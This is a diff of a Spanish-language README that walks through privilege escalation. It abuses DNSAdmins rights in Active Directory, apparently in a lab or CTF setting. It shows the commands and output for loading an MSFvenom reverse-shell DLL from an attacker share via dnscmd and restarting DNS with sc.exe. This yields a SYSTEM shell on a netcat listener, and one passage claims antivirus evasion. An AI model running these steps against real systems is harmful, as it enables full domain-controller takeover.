@@ -1,80 +1,125 @@
-## ¿Qué es LOTL? 
-Living off the Land es una técnica que consiste en aprovechar herramientas y funcionalidades legítimas del propio sistema operativo para ejecutar acciones ofensivas sin depender de herramientas externas.
 
-En este repositorio demostraré cómo el abuso de privilegios DNSAdmins en Active Directory puede permitir la modificación de la configuración del servicio DNS y facilitar técnicas como DLL Hijacking.
+## 1. ¿Qué es Living off the Land (LotL)?
 
-## ¿Qué necesita un atacante para lograrlo?
+Living off the Land es un enfoque utilizado durante la fase de post-explotación que consiste en aprovechar herramientas, binarios y funcionalidades legítimas del propio sistema operativo para ejecutar acciones ofensivas sin depender necesariamente de herramientas externas.
 
-Esta técnica pertenece a la fase de post-explotación, por lo que el atacante debe haber obtenido previamente acceso a la infraestructura y contar con credenciales de un usuario que pertenezca al grupo DNSAdmins en Active Directory (pero solo con el acceso, se pueden hacer muchas cosas) :) .
+En este repositorio demostraré cómo el abuso de privilegios DNSAdmins en Active Directory puede permitir modificar la configuración del servicio DNS y facilitar la carga de bibliotecas DLL.
 
-## Enumeración y Descubrimiento del Permiso 
-Una vez obtenido acceso a la infraestructura, nos toca enumerar, para darnos cuenta de que alcance tenemos y hasta donde podemos vulnerar la infraestructura. 
+## 2. ¿Qué necesita un atacante para lograrlo?
 
-Enumerar la lista de grupos, incluyendo grupos locales:
+Esta técnica pertenece a la fase de post-explotación. El atacante debe haber obtenido previamente acceso a la infraestructura y disponer de credenciales de un usuario miembro del grupo **DNSAdmins** en Active Directory.
 
-```cmd
-net localgroup , net group
-```
-Aqui estaremos viendo los grupos de dominio y los grupos locales a los que el usuario forma parte. 
+Este privilegio permite administrar determinados aspectos del servicio DNS y, bajo condiciones específicas, puede abrir oportunidades para ejecutar código con los privilegios de la cuenta que ejecuta dicho servicio.
 
-```cmd
-DnsAdmins
-```
-## Ejecución 
+## 3. Enumeración y descubrimiento de privilegios
 
-Luego de completar el proceso de enumeración, crearé una DLL utilizando ```MSFvenom```, configurada para establecer una conexión reversa hacia mi máquina atacante. La intención es aprovechar que el servicio DNS se ejecuta bajo la cuenta ```NT AUTHORITY\SYSTEM``` de modo que al cargar la DLL, la ejecución herede los privilegios de dicha cuenta.
+Una vez obtenido el acceso a la infraestructura, comienza el proceso de enumeración. El objetivo es identificar los grupos a los que pertenece el usuario y determinar el alcance de sus privilegios.
 
-Previamente, en otra terminal ya habre iniciado mi listener: 
+### Enumeración de grupos locales
 
 ```cmd
-sudo nc -nlvp 4444 (escojo este puerto porque fue en el cual configure mi dll) 
-
+net localgroup
 ```
-### Dentro de Windows 
 
+Este comando permite visualizar los grupos locales existentes en el equipo.
+
+### Enumeración de grupos del dominio
+
+```cmd
+net group /domain
 ```
-*Evil-WinRM* PS C:\Users\joseph\Documents> dnscmd.exe /config /serverlevelplugindll \\10.10.16.42\share\pwned.dll 
 
+Permite identificar los grupos existentes en el dominio.
+
+Para consultar los grupos a los que pertenece el usuario actual:
+
+```cmd
+whoami /groups
+```
+
+Durante esta etapa identificamos la pertenencia al grupo:
+
+```text
+DNSAdmins
+```
+
+Este descubrimiento es importante porque los miembros de DNSAdmins poseen capacidades administrativas sobre el servicio DNS.
+
+## 4. Ejecución — DLL Loading mediante DNSAdmins
+
+La lógica de esta técnica consiste en aprovechar los privilegios administrativos sobre el servicio DNS para modificar la propiedad `ServerLevelPluginDll`.
+
+El objetivo es conseguir que el servicio DNS cargue una biblioteca DLL controlada, aprovechando que el servicio se ejecuta bajo el contexto de seguridad de `NT AUTHORITY\SYSTEM`.
+
+### 4.1. Configuración de la DLL
+
+La biblioteca se genera utilizando MSFvenom y se configura para establecer una conexión reversa hacia la máquina atacante.
+
+La conexión debe utilizar un mecanismo de comunicación compatible con el listener seleccionado.
+
+### 4.2. Preparación del listener
+
+En la máquina atacante se prepara el puerto correspondiente para recibir la conexión:
+
+```bash
+sudo nc -nlvp 4444
+```
+
+### 4.3. Modificación de la configuración DNS
+
+Desde la sesión de administración remota de Windows, se utiliza `dnscmd.exe` para modificar la propiedad correspondiente:
+
+```powershell
+dnscmd.exe /config /serverlevelplugindll \\10.10.16.42\share\pwned.dll
+```
+
+Resultado:
+
+```text
 Registry property serverlevelplugindll successfully reset.
 Command completed successfully.
-
-*Evil-WinRM* PS C:\Users\joseph\Documents> sc.exe stop dns
-
-SERVICE_NAME: dns
-        TYPE               : 10  WIN32_OWN_PROCESS
-        STATE              : 3  STOP_PENDING
-                                (STOPPABLE, PAUSABLE, ACCEPTS_SHUTDOWN)
-        WIN32_EXIT_CODE    : 0  (0x0)
-        SERVICE_EXIT_CODE  : 0  (0x0)
-        CHECKPOINT         : 0x0
-        WAIT_HINT          : 0x0
-*Evil-WinRM* PS C:\Users\joseph\Documents> sc.exe start dns 
-
-SERVICE_NAME: dns
-        TYPE               : 10  WIN32_OWN_PROCESS
-        STATE              : 2  START_PENDING
-                                (NOT_STOPPABLE, NOT_PAUSABLE, IGNORES_SHUTDOWN)
-        WIN32_EXIT_CODE    : 0  (0x0)
-        SERVICE_EXIT_CODE  : 0  (0x0)
-        CHECKPOINT         : 0x0
-        WAIT_HINT          : 0x7d0
-        PID                : 356
-        FLAGS              :
-*Evil-WinRM* PS C:\Users\joseph\Documents> 
 ```
-Lo que hice fue cargar mi dll aprovechando la tecnica living of the land, reiniciar el servicio utilizando un recurso propio del sistema "sc.exe" stop and start, ya al reiniciar el sistema mi dll se cargo dentro de la memoria sin tocar el disco por lo cual no fue detectada por ningun antivirus, esto me permitio adquirir ejecucion remota de codigo con los permisos mas elevados del sistema en mi terminal en donde tengo el listener
 
+### 4.4. Reinicio del servicio DNS
+
+Para aplicar la configuración, se utiliza `sc.exe`, una herramienta nativa de Windows para administrar servicios.
+
+Detener el servicio:
+
+```powershell
+sc.exe stop dns
 ```
-┌──(joseph㉿archlinux)-[~/Desktop]
-└─$ sudo nc -nlvp 4444         
+
+Iniciar nuevamente el servicio:
+
+```powershell
+sc.exe start dns
+```
+
+Con el servicio iniciado, se puede comprobar si la biblioteca fue cargada correctamente.
+
+## 5. Resultado obtenido
+
+En la máquina atacante se observa la conexión entrante:
+
+```text
 listening on [any] 4444 ...
 connect to [10.10.16.42] from (UNKNOWN) [10.129.96.155] 50633
+
 Microsoft Windows [Version 10.0.14393]
 (c) 2016 Microsoft Corporation. All rights reserved.
 ```
-```
-C:\Windows\system32>whoami 
+
+Para verificar el contexto de seguridad de la sesión:
+
+```cmd
 whoami
+```
+
+Resultado:
+
+```text
 nt authority\system
 ```
+
 
